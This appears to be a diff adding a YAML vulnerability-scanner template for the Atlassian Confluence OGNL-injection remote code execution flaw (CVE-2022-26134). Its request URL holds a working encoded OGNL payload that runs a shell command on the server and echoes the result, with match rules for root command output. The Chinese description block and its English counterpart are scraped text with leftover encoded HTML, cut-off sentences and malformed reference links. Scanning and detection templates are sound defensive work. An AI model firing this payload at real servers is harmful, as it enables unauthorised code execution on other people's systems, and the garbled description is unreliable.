@@ -1,0 +1,104 @@
+Id:
+VulnIde: 'vuln-Tss-5440'
+Name: 'Atlassian Confluence 远程代码执行漏洞（CVE-2022-26134）'
+CVEId: 'CVE-2022-26134'
+PrivilegeVuln: 0
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: GET
+    Url: '/%24%7B%28%23a%3D%40org.apache.commons.io.IOUtils%40toString%28%40java.lang.Runtime%40getRuntime%28%29.exec%28%22id%22%29.getInputStream%28%29%2C%22utf-8%22%29%29.%28%40com.opensymphony.webwork.ServletActionContext%40getResponse%28%29.setHeader%28%22X-Cmd-Murat%22%2C%23a%29%29%7D/'
+    Headers: |-
+      Accept: */*
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/97.0.4692.71 Safari/537.36
+    PostData: |-
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      uid=0(root)
+      uid=33(www-data)
+      root:x:0:0
+      root:!:0:0
+      total  
+      <li>total
+      directory listing
+      phpinfo()
+      PHP Version
+      HELLO_RCE
+       System.Runtime
+TestDepth: single-domain
+Verification: unverified
+Confidence: 65
+Author: TestSecScan
+CweId: 'CWE-78'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】Atlassian Confluence 远程代码执行漏洞（CVE-2022-26134）
+  
+  【复现要点（语料节选）】
+  %3Cp%3E%3C!-- raw HTML omitted --%3E[UTE-2022-26134] Confluence预授权对象图导航语言（OGNL）注入%3C!-- raw HTML omitted --%3E%3C/p%3E
+  %3Chr%3E
+  %3Cp%3EConfluence is a web-based workspace collaboration product that is developed by %3Ca href="https://www.atlassian.com/software/confluence"%3EAtlassian%3C/a%3E. It can be deployed on-prem or as part of %3Ca href="https://www.atlassian.com/enterprise/cloud"%3EAtlassian Cloud%3C/a%3E. It consists of 3 key features: page, space and page tree.%3C/p%3E
+  %3Cul%3E
+  %3Cli%3E页面：您的内容存在于页面中--您在Confluence网站上创建的实时文档。您可以为几乎任何内容创建页面，从项目计划到会议笔记、故障排除指南、政策等。%3C/li%3E
+  %3Cli%3E空间：页面存储在空间中-您可以在其中协作工作并组织所有内容%3C/li%3E
+  %3Cli%3E页面树：使用分层页面树来组织空间内容，使查找工作变得快速、轻松。将页面嵌入相关空间和页面下，以几乎任何方式组织页面。%3C/li%3E
+  %3C/ul%3E
+  %3Cp%3E2022年6月02日20：00 UTC [Atlassian发布了安全咨询]（https://confluence.atlassian.com/doc/confluence-security-advisory-2022-06-02-1130377146.html），涉及影响Confluence服务器和Confluence数据中心产品的远程代码执行（RCE）漏洞。您可以在下面的内容中找到有关“UTE-2022-26134”漏洞的详细信息。%3C/p%3E
+  %3Cp%3E%3C!-- raw HTML omitted --%3E摘要：%3C!-- raw HTML omitted --%3EUTE-2022-26134 -Confluence服务器和数据中心中的严重未经身份验证的远程代码执行漏洞%3Cbr%3E
+  %3C!-- raw HTML omitted --%3E%3Cbr%3E
+  %3C!-- raw HTML omitted --%3E建议发布日期 ：%3C!-- raw HTML omitted --%3E2022 年 6 月 2
+  
+  【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+  【语料来源】xsssql（xsssql/aid-9254）
+Solution: |-
+  禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=109254
+  https://github.com/murataydemir/CVE-2022-26134
+  https://confluence.atlassian.com/doc/confluence-security-advisory-2022-06-02-1130377146.html），涉及影响Confluence服务器和Confluence数据中心产品的远程代码执行（RCE）漏洞。您可以在下面的内容中找到有关“UTE-2022-26134”漏洞的详细信息。%3C/p%3E
+  https://struts.apache.org/maven/struts2-core/apidocs/com/opensymphony/xwork2/util/TextParseUtil.html）（Confluence中文本解析实用程序的一部分）。由于ObserveVariables使用OGNL，因此将对攻击进行解析和评估。%3Cbr%3E
+  https://struts.apache.org/maven/struts2-core/apidocs/com/opensymphony/xwork2/ognl/OgnlValueStack.html#findValue-java.lang.String-）很重要，因为它是要评估的OGNL表达的起点。正如您在下面的片段中看到的那样，当利用此漏洞时，“TextParseUsil.Class”会调用“OgnlValueStack.findValue”。%3C/p%3E
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: Atlassian Confluence 远程代码执行漏洞（CVE-2022-26134）
+    Description: |
+      【语料描述】Atlassian Confluence 远程代码执行漏洞（CVE-2022-26134）
+      
+      【复现要点（语料节选）】
+      %3Cp%3E%3C!-- raw HTML omitted --%3E[UTE-2022-26134] Confluence预授权对象图导航语言（OGNL）注入%3C!-- raw HTML omitted --%3E%3C/p%3E
+      %3Chr%3E
+      %3Cp%3EConfluence is a web-based workspace collaboration product that is developed by %3Ca href="https://www.atlassian.com/software/confluence"%3EAtlassian%3C/a%3E. It can be deployed on-prem or as part of %3Ca href="https://www.atlassian.com/enterprise/cloud"%3EAtlassian Cloud%3C/a%3E. It consists of 3 key features: page, space and page tree.%3C/p%3E
+      %3Cul%3E
+      %3Cli%3E页面：您的内容存在于页面中--您在Confluence网站上创建的实时文档。您可以为几乎任何内容创建页面，从项目计划到会议笔记、故障排除指南、政策等。%3C/li%3E
+      %3Cli%3E空间：页面存储在空间中-您可以在其中协作工作并组织所有内容%3C/li%3E
+      %3Cli%3E页面树：使用分层页面树来组织空间内容，使查找工作变得快速、轻松。将页面嵌入相关空间和页面下，以几乎任何方式组织页面。%3C/li%3E
+      %3C/ul%3E
+      %3Cp%3E2022年6月02日20：00 UTC [Atlassian发布了安全咨询]（https://confluence.atlassian.com/doc/confluence-security-advisory-2022-06-02-1130377146.html），涉及影响Confluence服务器和Confluence数据中心产品的远程代码执行（RCE）漏洞。您可以在下面的内容中找到有关“UTE-2022-26134”漏洞的详细信息。%3C/p%3E
+      %3Cp%3E%3C!-- raw HTML omitted --%3E摘要：%3C!-- raw HTML omitted --%3EUTE-2022-26134 -Confluence服务器和数据中心中的严重未经身份验证的远程代码执行漏洞%3Cbr%3E
+      %3C!-- raw HTML omitted --%3E%3Cbr%3E
+      %3C!-- raw HTML omitted --%3E建议发布日期 ：%3C!-- raw HTML omitted --%3E2022 年 6 月 2
+      
+      【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+      【语料来源】xsssql（xsssql/aid-9254）
+    Solution: |
+      禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Remote Code Execution (xsssql aid-9254)
+    Description: |
+      [Corpus] Remote Code Execution in the component described by the article (aid-9254). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Never pass untrusted input to command/code execution functions; validate with allowlists; upgrade affected components promptly; restrict runtime account privileges.
+    AffectedProducts: ""
